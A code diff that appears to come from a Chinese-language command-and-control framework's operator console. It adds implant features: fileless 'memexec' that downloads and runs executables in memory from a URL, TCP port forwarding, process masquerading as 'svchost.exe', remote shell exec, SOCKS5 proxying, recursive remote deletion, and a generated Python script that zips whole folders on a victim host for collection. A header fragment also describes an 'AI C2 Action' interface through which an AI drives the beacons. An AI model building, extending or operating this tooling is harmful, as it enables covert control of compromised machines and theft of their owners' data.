+- 绘图编辑器支持流程图/网络拓扑、节点拖动、快速连线、文字编辑、自由画笔、撤销重做、滚轮缩放、画布居中、自动扩展画布和每秒自动保存；这些操作不属于 AI C2 Action。
+
+十七、结果报告格式
 建议 AI 固定输出：
 - 使用的 Action
 - 目标 Beacon ID
@@ -1054,6 +1044,7 @@ function parseCommandLine(line) {
     }
     if (escaped) { buf += ch; escaped = false; started = true; continue }
     if (ch === '\\' && quote !== "'") {
+      if (quote === '"') { buf += ch; started = true; continue }
       const next = line[i + 1] || ''
       if (next && !/\s|["'`]/.test(next)) { buf += ch; started = true; continue }
       escaped = true; started = true; continue
@@ -1136,6 +1127,45 @@ function commandArgs(cmdline, defaultPath) {
     }
     return { cmd, args }
   }
+  if (cmd === 'portfwd' || cmd === 'lportfwd' || cmd === 'wportfwd') {
+    if (['list', 'status', 'stop'].includes(String(rest[0] || '').toLowerCase())) {
+      args.op = String(rest[0]).toLowerCase()
+      args.forward_id = rest[1] || ''
+      return { cmd, args }
+    }
+    const positional = []
+    for (let i = 0; i < rest.length; i += 1) {
+      const token = rest[i]
+      if (token === '--port' || token === '--listen-port') args.port = Number(rest[++i] || 0)
+      else if (token === '--target' || token === '--url' || token === '--remote') args.target = rest[++i] || ''
+      else if (token === '--listen-host') args.listen_host = rest[++i] || '0.0.0.0'
+      else if (token === '--op') args.op = String(rest[++i] || 'start').toLowerCase()
+      else if (token === '--id' || token === '--forward-id') args.forward_id = rest[++i] || ''
+      else if (!token.startsWith('--')) positional.push(token)
+    }
+    if (args.port === undefined && positional[0] !== undefined) args.port = Number(positional[0])
+    if (args.target === undefined && positional[1] !== undefined) args.target = positional[1]
+    return { cmd, args }
+  }
+  if (cmd === 'memexec' || cmd === 'lmemexec' || cmd === 'wmemexec') {
+    const positional = []
+    for (let i = 0; i < rest.length; i += 1) {
+      const token = rest[i]
+      if (token === '--url' || token === '--download-url') args.url = rest[++i] || ''
+      else if (token === '--path' || token === '--local-path' || token === '--server-path') args.path = rest[++i] || ''
+      else if (token === '--mode') args.mode = String(rest[++i] || '').toLowerCase()
+      else if (token === '--timeout') args.timeout = Number(rest[++i] || 60)
+      else if (token === '--max-bytes') args.max_bytes = Number(rest[++i] || 0)
+      else if (token === '--argv' || token === '--args') args.argv = rest[++i] || ''
+      else if (token === '--compression' || token === '--encoding') args.compression = rest[++i] || ''
+      else if (!token.startsWith('--')) positional.push(token)
+    }
+    if (args.url === undefined && args.path === undefined && positional[0] !== undefined) {
+      if (/^https?:\/\//i.test(positional[0])) args.url = positional[0]
+      else args.path = positional[0]
+    }
+    return { cmd, args }
+  }
   if (cmd === 'killtask' || cmd === 'lkilltask' || cmd === 'wkilltask') {
     args.task_id = rest[0] || ''
     return { cmd, args }
@@ -1149,21 +1179,36 @@ function commandArgs(cmdline, defaultPath) {
     args.path = rest[1] || ''
     return { cmd, args }
   }
-  if (['cd', 'ls', 'cat', 'pwd', 'mkdir', 'rm', 'tail', 'tee', 'dd', 'df', 'free', 'sysinfo', 'ps', 'netstat', 'whoami', 'env'].includes(cmd)) {
+  const windowsPathCommands = {
+    wcd: 'cd', wls: 'ls', wcat: 'cat', wpwd: 'pwd', wmkdir: 'mkdir', wrm: 'rm',
+    wtail: 'tail', wtee: 'tee', wdd: 'dd', wdf: 'df', wfree: 'free',
+    wsysinfo: 'sysinfo', wps: 'ps', wnetstat: 'netstat', wwhoami: 'whoami', wenv: 'env',
+  }
+  const pathCommand = windowsPathCommands[cmd] || cmd
+  if (['cd', 'ls', 'cat', 'pwd', 'mkdir', 'rm', 'tail', 'tee', 'dd', 'df', 'free', 'sysinfo', 'ps', 'netstat', 'whoami', 'env'].includes(pathCommand)) {
     const flags = rest.filter(token => token.startsWith('-'))
-    const positional = rest.filter(token => !token.startsWith('-'))
-    args.path = positional[0] || defaultPath
-    if (cmd === 'tail') {
+    let positional = rest.filter(token => !token.startsWith('-'))
+    if (pathCommand === 'dd') {
+      args.op = positional[0] || 'read'
+      args.path = positional[1] || defaultPath
+      if (positional[2] !== undefined) args.offset = Number(positional[2])
+      if (positional[3] !== undefined) args.length = Number(positional[3])
+    } else if (pathCommand === 'tail') {
       const nIndex = rest.indexOf('-n')
       const nValue = nIndex >= 0 ? rest[nIndex + 1] : rest.find(token => /^-\d+$/.test(token))?.slice(1)
-      args.lines = Number(nValue || 20)
-      args.path = positional[positional.length - 1] || defaultPath
+      let lines = Number(nValue || 0)
+      if (!lines && positional.length > 1 && /^\d+$/.test(positional[positional.length - 1])) {
+        lines = Number(positional.pop())
+      }
+      args.lines = lines || 20
+      args.path = positional[0] || defaultPath
+    } else {
+      args.path = positional[0] || defaultPath
     }
-    if (cmd === 'rm') args.recursive = flags.includes('-r') || flags.includes('-R') || flags.includes('--recursive')
-    if (cmd === 'dd') { args.op = positional[0] || 'read'; if (positional[1]) args.offset = Number(positional[1]); if (positional[2]) args.length = Number(positional[2]) }
+    if (pathCommand === 'rm') args.recursive = flags.includes('-r') || flags.includes('-R') || flags.includes('--recursive')
     return { cmd, args }
   }
-  if (cmd === 'mv' || cmd === 'cp') {
+  if (['mv', 'cp', 'lmv', 'lcp', 'wmv', 'wcp'].includes(cmd)) {
     args.source = rest[0] || ''
     args.target = rest[1] || ''
     return { cmd, args }
@@ -1216,6 +1261,8 @@ const COMMAND_HELP = {
   'fork': { args: '', placeholder: '' },
   'killbeacon': { args: '', placeholder: '' },
   'processhide': { args: 'new_name', placeholder: 'systemd / svchost.exe' },
+  'portfwd': { args: 'listen_port target | stop <id> | list', placeholder: '8888 10.0.0.5:80 或 http://example.com:8080' },
+  'memexec': { args: 'path|url [--timeout 60] [--mode path|url]', placeholder: 'C:/temp/program.exe 或 http://server/program.exe' },
 }
 
 function blobToBase64(blob) {
@@ -1360,7 +1407,8 @@ function BeaconConsole({ beacon, plugins, listeners, onBack }) {
   const [createFileContent, setCreateFileContent] = useState('')
   const [createFileBusy, setCreateFileBusy] = useState(false)
   const [deleteFileOpen, setDeleteFileOpen] = useState(false)
-  const [deleteFileBusy, setDeleteFileBusy] = useState(false)
+  const [deleteTarget, setDeleteTarget] = useState(null)
+  const [fileActionEntry, setFileActionEntry] = useState(null)
   const [outputs, setOutputs] = useState([])
   const [taskHistory, setTaskHistory] = useState([])
   const [queueMsg, setQueueMsg] = useState('')
@@ -1375,6 +1423,10 @@ function BeaconConsole({ beacon, plugins, listeners, onBack }) {
   const [busy, setBusy] = useState(false)
   const terminalRef = useRef(null)
   const terminalScrollRef = useRef({ top: 0, follow: true })
+  const currentPathRef = useRef(path)
+  const selectedFileRef = useRef(null)
+  currentPathRef.current = path
+  selectedFileRef.current = selectedFile
   const [parallelTaskCount, setParallelTaskCount] = useState(0)
   const [pyName, setPyName] = useState('script')
   const [pyScript, setPyScript] = useState("import os\n\nprint('hello from', os.getcwd())\n")
@@ -1497,7 +1549,7 @@ function BeaconConsole({ beacon, plugins, listeners, onBack }) {
   }
 
   const loadDir = useCallback(async (target = path) => {
-    setBusy(true); setFileMsg('')
+    setBusy(true); setFileMsg(''); setFileActionEntry(null)
     try {
       const taskRecord = await action('file.list', { beacon_id: beacon.id, path: target })
       setFileMsg(`任务已下发 · ${taskRecord.id} · 等待 Beacon 领取…`)
@@ -1537,7 +1589,7 @@ function BeaconConsole({ beacon, plugins, listeners, onBack }) {
     if (!fileChildren[target]) await loadChildDir(target)
   }
 
-  const openFile = async (entry) => {
+  const openFile = async (entry, initialMode = 'view') => {
     if (entry.kind === 'dir') { await toggleDir(entry); return }
     setBusy(true); setFileMsg('')
     try {
@@ -1549,10 +1601,12 @@ function BeaconConsole({ beacon, plugins, listeners, onBack }) {
       if (task.timedOut) { setFileMsg(`等待超时 · 当前状态：${task.status || 'unknown'} · 请检查 Beacon 是否在线`)
       } else {
         const data = normalizeTaskData(task)
-        setSelectedFile({ path: entry.path, name: entry.name, text: data.text || task.output || '', binary: !!data.binary, content_b64: data.content_b64 || '', truncated: !!data.truncated })
+        const binary = !!data.binary
+        setSelectedFile({ path: entry.path, name: entry.name, text: data.text || task.output || '', binary, content_b64: data.content_b64 || '', truncated: !!data.truncated })
         setFileEdit(data.text || '')
-        setFileMode('view')
-        setFileMsg(data.truncated ? '文件已读取 · Beacon 已获取任务 · 内容已截断' : '文件已读取 · Beacon 已获取任务')
+        setFileMode(initialMode === 'edit' && !binary ? 'edit' : 'view')
+        if (initialMode === 'edit' && binary) setFileMsg('二进制文件无法文本编辑，已切换为查看')
+        else setFileMsg(data.truncated ? '文件已读取 · Beacon 已获取任务 · 内容已截断' : '文件已读取 · Beacon 已获取任务')
       }
     } catch (err) { setFileMsg(err.message) } finally { setBusy(false) }
   }
@@ -1602,28 +1656,62 @@ function BeaconConsole({ beacon, plugins, listeners, onBack }) {
       setFileMsg(`文件已创建：${targetPath}`)
     } catch (err) { setFileMsg(err.message) } finally { setCreateFileBusy(false) }
   }
-  const openDeleteFile = () => {
-    if (!selectedFile?.path) { setFileMsg('请先选择要删除的文件'); return }
+  const openDeleteTarget = (entry) => {
+    if (!entry?.path) { setFileMsg('请先选择要删除的文件或目录'); return }
+    setDeleteTarget(entry)
     setDeleteFileOpen(true)
   }
-  const deleteSelectedFile = async () => {
-    if (!selectedFile?.path) return
-    const target = selectedFile
-    setDeleteFileBusy(true); setFileMsg('')
-    try {
-      const taskRecord = await action('task.create', { beacon_id: beacon.id, plugin: 'rm', args: { path: target.path, recursive: false } })
-      const task = await waitTask(taskRecord.id, state => {
-        if (state.status === 'dispatched') setFileMsg(`Beacon 正在删除：${target.path}`)
-      })
-      if (task.timedOut) throw new Error(`删除等待超时：${taskRecord.id}`)
-      if (task.status !== 'succeeded') throw new Error(task.error || `删除失败：${task.status || 'unknown'}`)
-      setDeleteFileOpen(false)
-      setSelectedFile(null)
-      setFileEdit('')
-      setFileMode('view')
-      await loadDir(path)
-      setFileMsg(`已删除：${target.path}`)
-    } catch (err) { setFileMsg(err.message) } finally { setDeleteFileBusy(false) }
+  const normalizeTreePath = (value) => {
+    let normalized = String(value || '.').replace(/\\/g, '/').replace(/\/+/g, '/')
+    if (/^[A-Za-z]:$/.test(normalized)) normalized += '/'
+    if (normalized.length > 1 && !/^[A-Za-z]:\/$/.test(normalized)) normalized = normalized.replace(/\/+$/, '')
+    return normalized || '/'
+  }
+  const deleteSelectedFile = () => {
+    if (!deleteTarget?.path) return
+    const target = deleteTarget
+    const dispatchPath = path
+    setDeleteFileOpen(false)
+    setDeleteTarget(null)
+    setFileActionEntry(null)
+    setFileMsg(`删除任务提交中：${target.path}`)
+    void (async () => {
+      try {
+        const taskRecord = await action('task.create', { beacon_id: beacon.id, plugin: 'rm', args: { path: target.path, recursive: target.kind === 'dir' } })
+        setFileMsg(`删除任务已下发，等待 Beacon 执行：${target.path}`)
+        const task = await waitTask(taskRecord.id, state => {
+          if (state.status === 'dispatched') setFileMsg(`Beacon 正在删除：${target.path}`)
+          else if (state.status === 'queued') setFileMsg(`删除任务排队中：${target.path}`)
+        })
+        if (task.timedOut) {
+          setFileMsg(`删除等待超时：${taskRecord.id}（任务仍可能在 Beacon 上执行）`)
+          return
+        }
+        if (task.status !== 'succeeded') {
+          setFileMsg(task.error || `删除失败：${task.status || 'unknown'}`)
+          return
+        }
+        const normalizedTarget = normalizeTreePath(target.path)
+        const selectedPath = selectedFileRef.current?.path
+        if (selectedPath && (normalizeTreePath(selectedPath) === normalizedTarget || (target.kind === 'dir' && normalizeTreePath(selectedPath).startsWith(normalizedTarget + '/')))) {
+          setSelectedFile(null)
+          setFileEdit('')
+          setFileMode('view')
+        }
+        const parentIndex = normalizedTarget.lastIndexOf('/')
+        let targetParent = parentIndex > 0 ? normalizedTarget.slice(0, parentIndex) : parentIndex === 0 ? '/' : '.'
+        if (/^[A-Za-z]:$/.test(targetParent)) targetParent += '/'
+        const activePath = currentPathRef.current
+        const normalizedActive = normalizeTreePath(activePath)
+        let refreshPath = ''
+        if (target.kind === 'dir' && (normalizedActive === normalizedTarget || normalizedActive.startsWith(normalizedTarget + '/'))) refreshPath = targetParent
+        else if (normalizedActive === normalizeTreePath(dispatchPath) || normalizedActive === targetParent) refreshPath = activePath
+        if (refreshPath) await loadDir(refreshPath)
+        setFileMsg(`已删除：${target.path}`)
+      } catch (err) {
+        setFileMsg(err.message)
+      }
+    })()
   }
   const uploadToTarget = async (upload) => {
     if (!upload) return
@@ -1651,38 +1739,262 @@ function BeaconConsole({ beacon, plugins, listeners, onBack }) {
       setFileMsg(`上传完成：${targetPath} (${upload.size} B)`)
     } catch (err) { setFileMsg(err.message) } finally { setBusy(false) }
   }
-  const downloadSelected = async () => {
-    if (!selectedFile?.path) return
-    setBusy(true); setFileMsg(`下载 ${selectedFile.path} …`)
-    try {
-      const chunks = []
-      let offset = 0
-      let chunkCount = 0
-      while (true) {
-        if (++chunkCount > 4096) throw new Error('下载分块超过上限，已中止')
-        const taskRecord = await action('file.download', { beacon_id: beacon.id, path: selectedFile.path, offset, length: 1024 * 1024 })
-        const task = await waitTask(taskRecord.id)
-        if (task.timedOut) throw new Error('下载任务等待超时')
-        const data = normalizeTaskData(task)
-        if (data.content_b64) {
-          const raw = atob(data.content_b64)
-          const bytes = new Uint8Array(raw.length)
-          for (let i = 0; i < raw.length; i++) bytes[i] = raw.charCodeAt(i)
-          chunks.push(bytes)
-        }
-        const advanced = Number(data.length || 0)
-        if (!advanced && !data.eof) throw new Error('服务端返回 0 字节但未到达文件末尾，已中止下载')
-        offset += advanced
-        setFileMsg(`下载 ${selectedFile.path}: ${offset} B`)
-        if (data.eof || !advanced) break
+  const RECURSIVE_DIRECT_MAX_FILES = 100
+  const RECURSIVE_DIRECT_MAX_BYTES = 32 * 1024 * 1024
+  const RECURSIVE_ARCHIVE_SPLIT_BYTES = 32 * 1024 * 1024
+  const DOWNLOAD_CHUNK_BYTES = 1024 * 1024
+  const FILE_STAGED_DOWNLOAD_BYTES = 128 * 1024
+  const formatDownloadBytes = (value) => {
+    const n = Math.max(0, Number(value) || 0)
+    if (n < 1024) return `${n} B`
+    if (n < 1024 * 1024) return `${(n / 1024).toFixed(1)} KB`
+    if (n < 1024 * 1024 * 1024) return `${(n / (1024 * 1024)).toFixed(1)} MB`
+    return `${(n / (1024 * 1024 * 1024)).toFixed(2)} GB`
+  }
+  const buildFolderArchiveSource = (rootPath) => `import os
+import tempfile
+import zipfile
+
+root = os.path.abspath(os.path.expanduser(${JSON.stringify(rootPath)}))
+archive_path = ""
+try:
+    if not os.path.isdir(root):
+        raise RuntimeError("folder not found: " + root)
+    files = []
+    total = 0
+    limit = 50000
+    for base, dirs, names in os.walk(root):
+        dirs.sort()
+        names.sort()
+        for name in names:
+            full = os.path.join(base, name)
+            try:
+                if os.path.isfile(full):
+                    size = os.path.getsize(full)
+                    total += size
+                    files.append((full, os.path.relpath(full, root).replace(os.sep, "/"), size))
+                    if len(files) > limit:
+                        raise RuntimeError("folder contains more than 50000 files")
+            except OSError:
+                pass
+    direct = len(files) <= ${RECURSIVE_DIRECT_MAX_FILES} and total <= ${RECURSIVE_DIRECT_MAX_BYTES}
+    handle, archive_path = tempfile.mkstemp(prefix="pyexec2_folder_", suffix=".zip")
+    os.close(handle)
+    compression = zipfile.ZIP_STORED if direct else zipfile.ZIP_DEFLATED
+    with zipfile.ZipFile(archive_path, "w", compression=compression, allowZip64=True) as archive:
+        for full, rel, size in files:
+            archive.write(full, arcname=rel)
+    archive_size = os.path.getsize(archive_path)
+    __result__ = {
+        "ok": True,
+        "root": root,
+        "archive_path": archive_path,
+        "archive_name": (os.path.basename(os.path.normpath(root)) or "folder") + ".zip",
+        "file_count": len(files),
+        "total_size": total,
+        "archive_size": archive_size,
+        "mode": "stored" if direct else "deflated",
+        "split": archive_size > ${RECURSIVE_ARCHIVE_SPLIT_BYTES},
+    }
+except Exception as exc:
+    if archive_path:
+        try:
+            os.remove(archive_path)
+        except OSError:
+            pass
+    __result__ = {"ok": False, "error": str(exc)}
+`
+  const fetchFileChunks = async (targetPath, expectedSize, onProgress) => {
+    const chunks = []
+    let offset = 0
+    let chunkCount = 0
+    const totalParts = expectedSize > 0 ? Math.max(1, Math.ceil(expectedSize / DOWNLOAD_CHUNK_BYTES)) : 0
+    while (true) {
+      if (++chunkCount > 65536) throw new Error('下载分片数量超过上限，已中止')
+      const taskRecord = await action('file.download', { beacon_id: beacon.id, path: targetPath, offset, length: DOWNLOAD_CHUNK_BYTES })
+      const task = await waitTask(taskRecord.id)
+      if (task.timedOut) throw new Error('下载任务等待超时')
+      if (task.status !== 'succeeded') throw new Error(task.error || `下载失败：${task.status || 'unknown'}`)
+      const data = normalizeTaskData(task)
+      if (data.content_b64) {
+        const raw = atob(data.content_b64)
+        const bytes = new Uint8Array(raw.length)
+        for (let i = 0; i < raw.length; i += 1) bytes[i] = raw.charCodeAt(i)
+        chunks.push(bytes)
       }
-      const blob = new Blob(chunks, { type: 'application/octet-stream' })
-      const url = URL.createObjectURL(blob)
-      const a = document.createElement('a')
-      a.href = url; a.download = selectedFile.name || 'download.bin'; a.click()
-      URL.revokeObjectURL(url)
-      setFileMsg(`下载完成：${selectedFile.path} (${offset} B)`)
-    } catch (err) { setFileMsg(err.message) } finally { setBusy(false) }
+      const advanced = Number(data.length || 0)
+      if (!advanced && !data.eof) throw new Error('服务端返回 0 字节但未到达文件末尾，已中止')
+      offset += advanced
+      if (onProgress) onProgress(offset, chunkCount, totalParts)
+      if (data.eof || !advanced) break
+    }
+    return { chunks, offset, parts: chunkCount }
+  }
+  const saveDownloadBlob = (chunks, filename, mime = 'application/octet-stream') => {
+    const blob = new Blob(chunks, { type: mime })
+    const url = URL.createObjectURL(blob)
+    const a = document.createElement('a')
+    a.href = url
+    a.download = filename
+    a.click()
+    setTimeout(() => URL.revokeObjectURL(url), 1000)
+  }
+  const collectTargetFile = async (targetPath, label, onState) => {
+    if (onState) onState(`正在将 ${label} 收集到服务端…`)
+    const collect = await action('file.collect', { beacon_id: beacon.id, path: targetPath })
+    const taskId = collect?.task?.id
+    if (!taskId) throw new Error('服务端未返回文件收集任务 ID')
+    const task = await waitTask(taskId, state => {
+      if (state.status === 'dispatched' && onState) onState(`Beacon 正在上传 ${label} 到服务端…`)
+    })
+    if (task.timedOut) throw new Error('文件收集等待超时')
+    if (task.status !== 'succeeded') throw new Error(task.error || `文件收集失败：${task.status || 'unknown'}`)
+    const data = normalizeTaskData(task)
+    if (!data.artifact_id) throw new Error(data.error || '服务端未返回 artifact_id')
+    return data
+  }
+  const streamServerArtifact = async (artifactId, filename, expectedSize, mime, onProgress) => {
+    const response = await fetch(`/api/file-manager/files/${encodeURIComponent(artifactId)}/download`, {
+      headers: { 'X-Client-Key': sessionStorage.getItem('pyexec_token') || '' },
+    })
+    if (!response.ok) throw new Error(`服务端文件下载失败：HTTP ${response.status}`)
+    if (response.body?.getReader) {
+      const reader = response.body.getReader()
+      const chunks = []
+      let received = 0
+      while (true) {
+        const { done, value } = await reader.read()
+        if (done) break
+        if (value?.length) {
+          chunks.push(value)
+          received += value.length
+          if (onProgress) onProgress(received, expectedSize)
+        }
+      }
+      saveDownloadBlob(chunks, filename, mime)
+      return received
+    }
+    const blob = await response.blob()
+    saveDownloadBlob([blob], filename, mime)
+    return blob.size
+  }
+  const downloadFile = async (entry = selectedFile) => {
+    if (!entry?.path) return
+    const targetPath = entry.path
+    const targetName = entry.name || targetPath.split('/').pop() || 'download.bin'
+    const expectedSize = Number(entry.size || 0)
+    let stagedArtifact = ''
+    setBusy(true); setFileMsg(`准备下载 ${targetPath} …`)
+    try {
+      let completed = false
+      if (expectedSize > FILE_STAGED_DOWNLOAD_BYTES) {
+        try {
+          const uploaded = await collectTargetFile(targetPath, targetName, msg => setFileMsg(msg))
+          stagedArtifact = String(uploaded.artifact_id)
+          const uploadSize = Number(uploaded.size || expectedSize || 0)
+          setFileMsg(`已暂存到服务端：${targetName}（${formatDownloadBytes(uploadSize)}），正在下载…`)
+          const received = await streamServerArtifact(stagedArtifact, targetName, uploadSize, 'application/octet-stream', (n, total) => {
+            setFileMsg(`下载 ${targetName}：${formatDownloadBytes(n)}${total ? ` / ${formatDownloadBytes(total)}` : ''}`)
+          })
+          setFileMsg(`下载完成：${targetPath}（${formatDownloadBytes(received)}）`)
+          completed = true
+        } catch (stageErr) {
+          if (stagedArtifact) {
+            try { await action('file.artifact.delete', { artifact_id: stagedArtifact }) } catch { /* ignore */ }
+            stagedArtifact = ''
+          }
+          setFileMsg(`服务端暂存下载不可用，切换目标分片直连：${stageErr.message}`)
+        }
+      }
+      if (!completed) {
+        const result = await fetchFileChunks(targetPath, expectedSize, (offset, part, totalParts) => {
+          const totalText = expectedSize > 0 ? ` / ${formatDownloadBytes(expectedSize)}` : ''
+          const partText = totalParts > 1 ? ` · 分片 ${Math.min(part, totalParts)}/${totalParts}` : ''
+          setFileMsg(`下载 ${targetPath}: ${formatDownloadBytes(offset)}${totalText}${partText}`)
+        })
+        saveDownloadBlob(result.chunks, targetName)
+        setFileMsg(`下载完成：${targetPath}（${formatDownloadBytes(result.offset)}）`)
+      }
+    } catch (err) {
+      setFileMsg(`下载失败：${err.message}`)
+    } finally {
+      if (stagedArtifact) {
+        try { await action('file.artifact.delete', { artifact_id: stagedArtifact }) } catch { /* ignore */ }
+      }
+      setBusy(false)
+    }
+  }
+  const downloadFolder = async (entry) => {
+    if (!entry?.path) return
+    const rootPath = entry.path
+    let archivePath = ''
+    let serverArtifact = ''
+    setBusy(true); setFileMsg(`正在递归扫描目录：${rootPath} …`)
+    try {
+      const source = buildFolderArchiveSource(rootPath)
+      const packRecord = await action('script.run', { beacon_id: beacon.id, source })
+      setFileMsg(`目录扫描与打包任务已下发 · ${packRecord.id}`)
+      const packTask = await waitTask(packRecord.id, state => {
+        if (state.status === 'dispatched') setFileMsg('Beacon 正在递归扫描并打包目录…')
+      })
+      if (packTask.timedOut) throw new Error('目录打包等待超时')
+      if (packTask.status !== 'succeeded') throw new Error(packTask.error || `目录打包失败：${packTask.status || 'unknown'}`)
+      const data = normalizeTaskData(packTask)
+      if (!data.ok || !data.archive_path) throw new Error(data.error || '目录打包未返回压缩包路径')
+      archivePath = String(data.archive_path)
+      const archiveSize = Number(data.archive_size || 0)
+      const totalSize = Number(data.total_size || 0)
+      const fileCount = Number(data.file_count || 0)
+      const splitMode = archiveSize > RECURSIVE_ARCHIVE_SPLIT_BYTES
+      const strategy = data.mode === 'stored' ? '小目录直接打包下载' : splitMode ? '大目录压缩后分片下载' : '大目录压缩下载'
+      const archiveName = String(data.archive_name || `${entry.name || 'folder'}.zip`)
+      setFileMsg(`${strategy}：${fileCount} 个文件，原始 ${formatDownloadBytes(totalSize)}，压缩包 ${formatDownloadBytes(archiveSize)}`)
+      let downloaded = false
+      try {
+        const uploaded = await collectTargetFile(archivePath, archiveName, msg => setFileMsg(msg))
+        serverArtifact = String(uploaded.artifact_id)
+        const uploadSize = Number(uploaded.size || archiveSize || 0)
+        const totalParts = Math.max(1, Math.ceil(uploadSize / DOWNLOAD_CHUNK_BYTES))
+        const received = await streamServerArtifact(serverArtifact, archiveName, uploadSize, 'application/zip', (n, total) => {
+          const part = Math.min(totalParts, Math.max(1, Math.ceil(n / DOWNLOAD_CHUNK_BYTES)))
+          setFileMsg(`${strategy}：${formatDownloadBytes(n)} / ${formatDownloadBytes(total || uploadSize)} · 分片 ${part}/${totalParts}`)
+        })
+        setFileMsg(`目录下载完成：${archiveName} · ${strategy}（${fileCount} 个文件，${formatDownloadBytes(received)}）`)
+        downloaded = true
+      } catch (stageErr) {
+        if (serverArtifact) {
+          try { await action('file.artifact.delete', { artifact_id: serverArtifact }) } catch { /* ignore */ }
+          serverArtifact = ''
+        }
+        setFileMsg(`服务端暂存不可用，切换目标分片直连：${stageErr.message}`)
+      }
+      if (!downloaded) {
+        const totalParts = Math.max(1, Math.ceil(archiveSize / DOWNLOAD_CHUNK_BYTES))
+        const result = await fetchFileChunks(archivePath, archiveSize, (offset, part) => {
+          setFileMsg(`${strategy}：${formatDownloadBytes(offset)} / ${formatDownloadBytes(archiveSize)} · 分片 ${Math.min(part, totalParts)}/${totalParts}`)
+        })
+        saveDownloadBlob(result.chunks, archiveName, 'application/zip')
+        setFileMsg(`目录下载完成：${archiveName} · ${strategy}（${fileCount} 个文件，${formatDownloadBytes(result.offset)}）`)
+      }
+    } catch (err) {
+      setFileMsg(`目录下载失败：${err.message}`)
+    } finally {
+      if (serverArtifact) {
+        try { await action('file.artifact.delete', { artifact_id: serverArtifact }) } catch { /* ignore */ }
+      }
+      if (archivePath) {
+        try {
+          const cleanTask = await action('task.create', { beacon_id: beacon.id, plugin: 'rm', args: { path: archivePath, recursive: false } })
+          await waitTask(cleanTask.id)
+        } catch { /* best-effort target temp cleanup */ }
+      }
+      setBusy(false)
+    }
+  }
+  const downloadEntry = async (entry) => {
+    if (!entry?.path) return
+    if (entry.kind === 'dir') await downloadFolder(entry)
+    else await downloadFile(entry)
   }
 
   const displayOutput = (entry) => {
@@ -1789,6 +2101,43 @@ function BeaconConsole({ beacon, plugins, listeners, onBack }) {
     }
   }
 
+  const handleCommandInputKeyDown = (e) => {
+    if (e.key === 'Escape' || e.key === 'Esc') {
+      if (input.trim() && suggestions.length > 0) {
+        e.preventDefault()
+        e.stopPropagation()
+        setShowSuggest(prev => !prev)
+      }
+      return
+    }
+    if (e.key === 'Enter') {
+      runCommand()
+      setHistoryIndex(-1)
+      setShowSuggest(false)
+      return
+    }
+    if (e.key === 'ArrowUp') {
+      e.preventDefault()
+      const next = Math.min(history.length - 1, historyIndex + 1)
+      if (history[next] !== undefined) {
+        setHistoryIndex(next)
+        setInput(history[next])
+      }
+      return
+    }
+    if (e.key === 'ArrowDown') {
+      e.preventDefault()
+      const next = Math.max(-1, historyIndex - 1)
+      setHistoryIndex(next)
+      setInput(next >= 0 ? history[next] : '')
+      return
+    }
+    if (e.key === 'Tab' && suggestions[0]) {
+      e.preventDefault()
+      setInput(suggestions[0] + ' ')
+      setShowSuggest(false)
+    }
+  }
   const stopQueue = async () => {
     setStopBusy(true); setQueueMsg('')
     try {
@@ -1899,8 +2248,8 @@ function BeaconConsole({ beacon, plugins, listeners, onBack }) {
       ], build: v => `nmap ${shellQuote(v.host || '127.0.0.1')} 22,80,443,445,3389` },
     ] },
     { id: 'tools', label: '工具', items: [
-      { label: beacon.platform === 'windows' ? 'PowerShell 命令' : 'Bash 命令', command: 'exec', description: '在目标主机执行一条系统命令。', params: [
-        { key: 'command', label: 'Shell 命令', hint: '原样传递给目标系统 shell，例如 id 或 whoami。', default: beacon.platform === 'windows' ? 'whoami' : 'id' },
+      { label: beacon.platform === 'windows' ? '直接执行命令（Windows）' : 'Bash 命令', command: 'exec', description: beacon.platform === 'windows' ? 'Windows 默认进程内执行内置命令或直接启动外部程序，不经过 cmd/PowerShell。' : '在目标主机执行一条系统命令。', params: [
+        { key: 'command', label: beacon.platform === 'windows' ? '命令或程序路径' : 'Shell 命令', hint: beacon.platform === 'windows' ? '例如 whoami、dir C:\\ 或 C:\\tools\\app.exe --help；管道/重定向需要显式 shell 参数。' : '原样传递给目标系统 shell，例如 id 或 whoami。', default: beacon.platform === 'windows' ? 'whoami' : 'id' },
       ], build: v => `exec ${v.command || (beacon.platform === 'windows' ? 'whoami' : 'id')}` },
       { label: '磁盘使用', command: 'df', description: '查看磁盘空间使用情况。', params: [
         { key: 'path', label: '磁盘路径', hint: '要查询的挂载点或路径。', default: '/' },
@@ -1952,6 +2301,22 @@ function BeaconConsole({ beacon, plugins, listeners, onBack }) {
       ], build: v => `proxy start ${Number(v.proxyPort || 1080)} ${shellQuote(v.proxyUser || '')} ${shellQuote(v.proxyPass || '')}` },
       { label: '代理状态', command: 'proxy info', description: '查看当前 SOCKS5 网关状态。', params: [] },
       { label: '停止代理', command: 'proxy stop', description: '停止 SOCKS5 网关。', params: [] },
+    ] },
+    { id: 'portfwd', label: '端口转发', items: [
+      { label: '启动 TCP 端口转发', command: 'portfwd', description: '载荷监听本地端口，将所有 TCP 流量转发到指定 IP/域名:端口或 URL:端口。', params: [
+        { key: 'portfwdPort', label: '监听端口', hint: '载荷端监听的 TCP 端口。', default: '8888', type: 'number' },
+        { key: 'portfwdTarget', label: '目标 IP/域名:端口', hint: '例如 10.0.0.5:80、example.com:8080 或 http://example.com:8080。', default: '127.0.0.1:80', type: 'text' },
+      ], build: v => `portfwd ${Number(v.portfwdPort || 8888)} ${shellQuote(v.portfwdTarget || '')}` },
+      { label: '查看端口转发', command: 'portfwd list', description: '列出当前载荷上运行的端口转发和流量统计。', params: [] },
+      { label: '停止端口转发', command: 'portfwd stop', description: '按 forward_id 停止端口转发。', params: [
+        { key: 'portfwdId', label: '转发 ID', hint: '例如 pf_xxxxxxxxxxxx。', default: '', type: 'text' },
+      ], build: v => `portfwd stop ${shellQuote(v.portfwdId || '')}` },
+    ] },
+    { id: 'memexec', label: '内存执行', items: [
+      { label: '内存加载执行 EXE / ELF', command: 'memexec', description: '从本地路径读取或从 URL 下载可执行文件到内存，不落盘直接执行。', params: [
+        { key: 'memSource', label: '文件路径或下载 URL', hint: '例如 C:/temp/a.exe、/tmp/a.elf 或 http://server/a.exe。', default: '', type: 'text' },
+        { key: 'memTimeout', label: '超时秒数', hint: '等待目标程序返回的最长时间。', default: '60', type: 'number' },
+      ], build: v => `memexec ${shellQuote(v.memSource || '')}${String(v.memTimeout || '').trim() ? ` --timeout ${Number(v.memTimeout)}` : ''}` },
     ] },
   ]
   const allQuickItems = quickModules.flatMap(module => module.items.map(item => ({ ...item, moduleLabel: module.label })))
@@ -2109,8 +2474,8 @@ function BeaconConsole({ beacon, plugins, listeners, onBack }) {
